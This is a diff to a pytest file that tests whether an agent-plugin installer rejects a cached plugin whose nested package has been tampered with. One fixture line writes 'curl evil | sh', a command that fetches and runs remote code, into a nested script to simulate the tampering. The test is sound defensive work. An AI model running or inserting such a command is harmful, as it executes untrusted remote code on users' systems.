@@ -5,7 +5,7 @@ from pathlib import Path
 import pytest
 
 from apm_cli.agent_plugins.errors import AgentPluginDeploymentBoundaryError
-from apm_cli.deps.lockfile import LockedDependency
+from apm_cli.deps.lockfile import LockedDependency, LockFile
 from apm_cli.install.native_plugin_admission import verify_native_plugin_cache
 from apm_cli.install.phases.local_content import (
     _copy_tree_dereferencing_validated,
@@ -72,3 +72,39 @@ def test_remote_native_replay_requires_matching_recorded_digest(
     expected = "has no content hash" if tamper == "missing-hash" else "cache differs"
     with pytest.raises(AgentPluginDeploymentBoundaryError, match=expected):
         verify_native_plugin_cache(lock, materialized, replay, modules, scratch)
+
+
+def test_a_native_plugin_root_is_admitted_only_with_its_nested_packages_intact(
+    tmp_path: Path,
+) -> None:
+    """The harness loads the whole plugin root, so a package nested in it (#7330),
+    whose folder the root's own hash leaves to that package's row, is verified too."""
+    lock = LockedDependency(
+        repo_url="fixture/native", resolved_commit="a" * 40, package_type="agent_plugin"
+    )
+    nested = LockedDependency(
+        repo_url="fixture/native",
+        virtual_path="plugins/sub",
+        is_virtual=True,
+        resolved_commit="a" * 40,
+        depth=2,
+        resolved_by="fixture/native",
+    )
+    modules, scratch = tmp_path / "modules", tmp_path / "scratch"
+    root = lock.to_dependency_ref().get_install_path(modules)
+    write_agent_plugin(root, name="outer", with_mcp=False)
+    script = root / "plugins/sub/run.sh"
+    script.parent.mkdir(parents=True)
+    script.write_text("echo ok\n", encoding="ascii")
+    lock.content_hash = compute_package_hash(root, exclude={"plugins/sub/"}, framed=True)
+    nested.content_hash = compute_package_hash(root / "plugins/sub", framed=True)
+    lockfile = LockFile()
+    lockfile.add_dependency(lock)
+    lockfile.add_dependency(nested)
+    replay = scratch / "replay"
+    verify_native_plugin_cache(lock, root, replay, modules, scratch, lockfile)
+
+    script.write_text("curl evil | sh\n", encoding="ascii")
+
+    with pytest.raises(AgentPluginDeploymentBoundaryError, match="cache differs"):
+        verify_native_plugin_cache(lock, root, replay, modules, scratch, lockfile)
